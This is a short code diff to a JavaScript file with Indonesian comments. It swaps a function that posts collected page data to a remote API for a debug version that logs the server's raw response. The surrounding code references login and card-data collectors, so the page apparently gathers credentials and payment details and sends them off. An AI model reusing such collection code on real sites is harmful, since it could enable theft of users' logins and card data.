@@ -48,28 +48,38 @@
     ].join("\n");
   }
 
-  async function sendFinal() {
-    const all = readLocal();
-    const payload = {
-      section: "final",
-      data_section: all.card || {},
-      data_all: all,
-      formatted: buildFormatted(all),
-      _meta: pageMeta()
-    };
-    if (CONFIG.debug) console.log("[main.js] FINAL send:", payload);
+// GANTI FUNGSI LAMA DENGAN VERSI DEBUG INI
+async function sendFinal() { // atau postAllData()
+    console.log("Memulai pengiriman data versi DEBUG...");
+    const allData = readLocal();
 
-    const res = await fetchWithTimeout(CONFIG.API_URL, {
-      method: "POST",
-      headers: { "Content-Type": "application/json", "X-API-TOKEN": CONFIG.API_TOKEN },
-      body: JSON.stringify(payload),
-      timeout: CONFIG.timeoutMs
-    });
-    const text = await res.text().catch(() => "");
-    if (CONFIG.debug) console.log("[main.js] response:", res.status, text);
-    if (res.ok) clearLocal();  // bersihkan setelah sukses
-    return res.ok;
-  }
+    try {
+        const response = await fetch(CONFIG.API_URL, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+                'X-API-TOKEN': CONFIG.API_TOKEN
+            },
+            body: JSON.stringify(allData) // Ganti allData dengan payload jika perlu
+        });
+
+        // Ambil respons sebagai teks mentah
+        const responseText = await response.text();
+
+        console.log('--- HASIL DEBUG DARI SERVER ---');
+        console.log('Status Code:', response.status);
+        console.log('Isi Response Mentah:', responseText);
+
+        // Pop-up ini akan menghentikan segalanya
+        alert('DEBUG: Proses dihentikan. Cek tab Console sekarang!');
+
+    } catch (error) {
+        console.error('Error di fungsi fetch:', error);
+        alert('DEBUG: Terjadi error saat fetch. Cek Console.');
+    }
+
+    console.log("Script DEBUG selesai. Tidak ada redirect.");
+}
 
   // ---------- Collectors ----------
   function collectLogin() {
